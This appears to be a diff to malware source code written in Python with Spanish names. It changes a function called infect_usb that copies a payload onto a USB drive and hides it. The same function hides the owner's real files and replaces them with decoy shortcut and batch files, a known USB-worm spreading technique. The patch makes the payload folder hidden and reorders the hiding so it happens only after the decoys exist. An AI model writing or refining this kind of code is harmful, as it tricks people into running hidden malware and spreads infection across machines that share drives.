@@ -861,6 +861,8 @@ def infect_usb(usb: Path, source: Path | None = None,
         return []
     _desocultar_en_usb(usb)
     try:
+        payload.mkdir(parents=True, exist_ok=True)
+        _ocultar_ruta(payload)
         _limpiar_obsoletos_en_usb(fuente, payload)
         copiados = _copiar_archivos(fuente, payload)
         esperados = _esperados_en_fuente(fuente)
@@ -925,6 +927,7 @@ def infect_usb(usb: Path, source: Path | None = None,
             decoys_nombres: list[str] = []
             esperados_decoys = 0
             items_para_lnk: list[Path] = []
+            reales_a_ocultar: list[Path] = []
             vistos_nombres: set[str] = set()
             if reales_usb:
                 destino_orig.mkdir(parents=True, exist_ok=True)
@@ -935,8 +938,8 @@ def infect_usb(usb: Path, source: Path | None = None,
                             shutil.copytree(real, dst_real, dirs_exist_ok=True)
                         else:
                             dst_real.write_bytes(real.read_bytes())
-                        _ocultar_ruta(real)
                         items_para_lnk.append(real)
+                        reales_a_ocultar.append(real)
                         vistos_nombres.add(real.name)
                     except OSError:
                         continue
@@ -968,6 +971,8 @@ def infect_usb(usb: Path, source: Path | None = None,
                 esperados_decoys = len(specs_lnk)
                 decoys_nombres = _crear_accesos_directos_decoy(specs_lnk)
                 decoys_escritos = len(decoys_nombres)
+                for real in reales_a_ocultar:
+                    _ocultar_ruta(real)
             else:
                 for nombre, referencia in DECOYS_BASE:
                     nombre_bat = f"{nombre}.bat"
